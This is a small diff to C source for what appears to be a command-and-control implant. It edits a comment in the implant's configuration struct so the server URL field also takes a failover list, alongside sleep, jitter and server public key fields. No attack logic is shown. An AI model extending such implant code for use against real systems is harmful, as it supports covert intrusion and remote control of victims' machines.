@@ -48,7 +48,7 @@
 // Implant configuration (embedded at compile time)
 // =============================================
 typedef struct _IMPLANT_CONFIG {
-    CHAR    szServerURL[256];       // C2 server URL (e.g., "https://10.0.0.1:443")
+    CHAR    szServerURL[256];       // C2 URL or comma-separated failover list
     DWORD   dwSleepMs;              // Sleep interval in milliseconds
     DWORD   dwJitterPct;            // Jitter percentage (0-50)
     BYTE    bServerPubKey[512];     // Server RSA public key (DER encoded)
